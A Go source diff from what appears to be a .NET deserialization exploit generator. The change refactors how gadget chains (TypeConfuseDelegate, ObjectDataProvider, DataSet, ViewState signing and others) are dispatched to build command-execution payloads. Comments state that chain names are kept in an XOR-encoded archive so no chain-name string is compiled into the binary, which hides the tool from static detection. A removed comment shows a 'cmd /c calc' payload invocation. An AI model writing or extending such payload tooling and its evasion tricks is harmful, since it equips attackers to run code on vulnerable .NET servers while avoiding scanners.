@@ -10,31 +10,15 @@ import (
 )
 
 // chainMetadata is the on-disk chain definition. Names, aliases,
-// descriptions and params live in the XOR-encoded archive; Generator is a
-// numeric dispatch ID so no chain-name string literal is compiled into Go.
+// descriptions, params and formatters live in the XOR-encoded archive. Plan is
+// an opaque ID into static/plans.json, so no chain-name string literal is
+// compiled into Go.
 type chainMetadata struct {
 	gadget.ChainSpec
-	Generator int `json:"generator"`
+	Plan string `json:"plan"`
 }
 
-// Generator dispatch IDs. Keep these in sync with static/chains.json order.
-const (
-	genTypeConfuseDelegate = iota
-	genTextFormattingRunProperties
-	genWindowsIdentity
-	genClaimsPrincipal
-	genObjectDataProvider
-	genDataSet
-	genDataSetTypeSpoof
-	genDataSetXMLDiffGram
-	genObjectRef
-	genVeeamCryptoKeyInfo
-	genDLLReflection
-	genAxHostStateDLL
-)
-
-// chainSpecs loads chain metadata (names, aliases, descriptions, params and
-// formatters) from the XOR-encoded static resource archive.
+// chainSpecs loads chain metadata from the XOR-encoded static resource archive.
 func chainSpecs() []chainMetadata {
 	raw, err := readResource("chains.json")
 	if err != nil {
@@ -70,10 +54,17 @@ func newProvider() *provider {
 		byName:  make(map[string]int, len(rawSpecs)*3),
 	}
 	for idx, raw := range rawSpecs {
+		if raw.Plan == "" {
+			panic(fmt.Sprintf("dotnet: chain %q has no plan id", raw.Name))
+		}
+		if _, ok := lookupPlan(raw.Plan); !ok {
+			panic(fmt.Sprintf("dotnet: chain %q references unknown plan %q", raw.Name, raw.Plan))
+		}
+
 		// Deep-copy the spec and expose the optional formatter as a trailing
-		// positional parameter, so legacy calls such as
-		// `CreateDataSet cmd "/c calc" SOAPFormatter` keep working through
-		// the CLI positional fallback.
+		// positional parameter, so legacy positional calls such as
+		// `Create<Name> value1 value2 Formatter` keep working through the CLI
+		// positional fallback.
 		spec := cloneChainSpec(raw.ChainSpec)
 		if len(spec.Formatters) > 0 {
 			spec.Params = append(spec.Params, gadget.ParamSpec{
@@ -83,11 +74,11 @@ func newProvider() *provider {
 				Default: spec.Formatters[0],
 			})
 		}
-		p.entries[idx] = chainMetadata{ChainSpec: spec, Generator: raw.Generator}
+		p.entries[idx] = chainMetadata{ChainSpec: spec, Plan: raw.Plan}
 
 		p.byName[gadget.NormalizeName(spec.Name)] = idx
-		// The upstream/pre-refactor API exposed every gadget as Create<Name>
-		// (for example CreateTypeConfuseDelegate); accept both spellings.
+		// The upstream/pre-refactor API exposed every gadget as Create<Name>;
+		// accept both spellings.
 		p.byName[gadget.NormalizeName("Create"+spec.Name)] = idx
 		for _, alias := range spec.Aliases {
 			key := gadget.NormalizeName(alias)
@@ -169,13 +160,86 @@ func missingParam(spec gadget.ChainSpec, name string) error {
 	return fmt.Errorf("dotnet: gadget %q requires parameter %q (expected parameters: %s)", spec.Name, name, strings.Join(names, ", "))
 }
 
-// Generate builds a payload for the named gadget using req.
+// requestBindings maps the public Request fields onto the generic plan
+// parameter names. Positional Args remain a fallback exactly as before.
+func requestBindings(req *gadget.Request, formatter string) map[string]any {
+	program := req.Program
+	if program == "" {
+		program = positionalArg(req, 0)
+	}
+	programArg := req.ProgramArg
+	if programArg == "" {
+		programArg = positionalArg(req, 1)
+	}
+	url := req.URL
+	if url == "" {
+		url = positionalArg(req, 0)
+	}
+	data := string(req.Data)
+
+	return map[string]any{
+		"program":     program,
+		"program_arg": programArg,
+		"url":         url,
+		"data":        data,
+		"payload":     data,
+		"formatter":   formatter,
+		"timestamp":   req.Timestamp,
+	}
+}
+
+func bindingKey(paramName string) string {
+	switch gadget.NormalizeName(paramName) {
+	case "program":
+		return "program"
+	case "programarg":
+		return "program_arg"
+	case "url":
+		return "url"
+	case "data", "payload":
+		return "data"
+	case "formatter":
+		return "formatter"
+	default:
+		return gadget.NormalizeName(paramName)
+	}
+}
+
+func checkRequiredParams(spec gadget.ChainSpec, bindings map[string]any) error {
+	for _, param := range spec.Params {
+		if !param.Required {
+			continue
+		}
+		key := bindingKey(param.Name)
+		value, ok := bindings[key]
+		if !ok {
+			return missingParam(spec, param.Name)
+		}
+		switch v := value.(type) {
+		case string:
+			if v == "" {
+				return missingParam(spec, param.Name)
+			}
+		case []byte:
+			if len(v) == 0 {
+				return missingParam(spec, param.Name)
+			}
+		case nil:
+			return missingParam(spec, param.Name)
+		}
+	}
+	return nil
+}
+
+// Generate builds a payload for the named gadget using req. The name is
+// resolved through the static metadata registry to an opaque plan ID; the
+// generic plan assembler does the rest.
 func (p *provider) Generate(name string, req *gadget.Request) ([]byte, error) {
 	if req == nil {
 		return nil, fmt.Errorf("dotnet: nil request for gadget %q", name)
 	}
 
-	spec, ok := p.Get(name)
+	idx, ok := p.byName[gadget.NormalizeName(name)]
 	if !ok {
 		names := make([]string, 0, len(p.entries))
 		for _, entry := range p.entries {
@@ -185,167 +249,22 @@ func (p *provider) Generate(name string, req *gadget.Request) ([]byte, error) {
 
 		return nil, fmt.Errorf("dotnet: unknown gadget %q (available: %s)", name, strings.Join(names, ", "))
 	}
-	generator := p.entries[p.byName[gadget.NormalizeName(name)]].Generator
-
-	formatter, err := p.resolveFormatter(spec, req.Formatter)
+	entry := p.entries[idx]
+	formatter, err := p.resolveFormatter(entry.ChainSpec, req.Formatter)
 	if err != nil {
 		return nil, err
 	}
 
-	command := func() (string, string, error) {
-		program := req.Program
-		if program == "" {
-			program = positionalArg(req, 0)
-		}
-		if program == "" {
-			return "", "", missingParam(spec, "Program")
-		}
-
-		programArg := req.ProgramArg
-		if programArg == "" {
-			programArg = positionalArg(req, 1)
-		}
-
-		return program, programArg, nil
+	bindings := requestBindings(req, formatter)
+	if err := checkRequiredParams(entry.ChainSpec, bindings); err != nil {
+		return nil, err
 	}
 
-	url := func() (string, error) {
-		value := req.URL
-		if value == "" {
-			value = positionalArg(req, 0)
-		}
-		if value == "" {
-			return "", missingParam(spec, "URL")
-		}
-
-		return value, nil
+	payload, err := executePlan(entry.Plan, bindings, formatter)
+	if err != nil {
+		return nil, fmt.Errorf("dotnet: gadget %q: %w", entry.Name, err)
 	}
-
-	data := func() ([]byte, error) {
-		if len(req.Data) == 0 {
-			return nil, missingParam(spec, "Data")
-		}
-
-		return req.Data, nil
-	}
-
-	var (
-		payload string
-	)
-	switch generator {
-	case genTypeConfuseDelegate:
-		program, programArg, err := command()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateTypeConfuseDelegate(program, programArg, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genTextFormattingRunProperties:
-		program, programArg, err := command()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateTextFormattingRunProperties(program, programArg, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genWindowsIdentity:
-		program, programArg, err := command()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateWindowsIdentity(program, programArg, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genClaimsPrincipal:
-		program, programArg, err := command()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateClaimsPrincipal(program, programArg, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genObjectDataProvider:
-		program, programArg, err := command()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateObjectDataProvider(program, programArg, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genDataSet:
-		program, programArg, err := command()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateDataSet(program, programArg, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genDataSetTypeSpoof:
-		program, programArg, err := command()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateDataSetTypeSpoof(program, programArg, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genDataSetXMLDiffGram:
-		raw, err := data()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateDataSetXMLDiffGram(string(raw))
-		if err != nil {
-			return nil, err
-		}
-	case genObjectRef:
-		value, err := url()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateObjectRef(value, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genVeeamCryptoKeyInfo:
-		value, err := url()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateVeeamCryptoKeyInfo(value, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genDLLReflection:
-		raw, err := data()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateDLLReflection(raw, formatter)
-		if err != nil {
-			return nil, err
-		}
-	case genAxHostStateDLL:
-		raw, err := data()
-		if err != nil {
-			return nil, err
-		}
-		payload, err = CreateAxHostStateDLL(raw, formatter)
-		if err != nil {
-			return nil, err
-		}
-	default:
-		return nil, fmt.Errorf("dotnet: gadget %q is registered without a generator", spec.Name)
-	}
-
-	return []byte(payload), nil
+	return payload, nil
 }
 
 // WrapViewState signs (legacy machineKey mode) or encrypts (modern Protect mode) an ASP.NET ViewState payload.
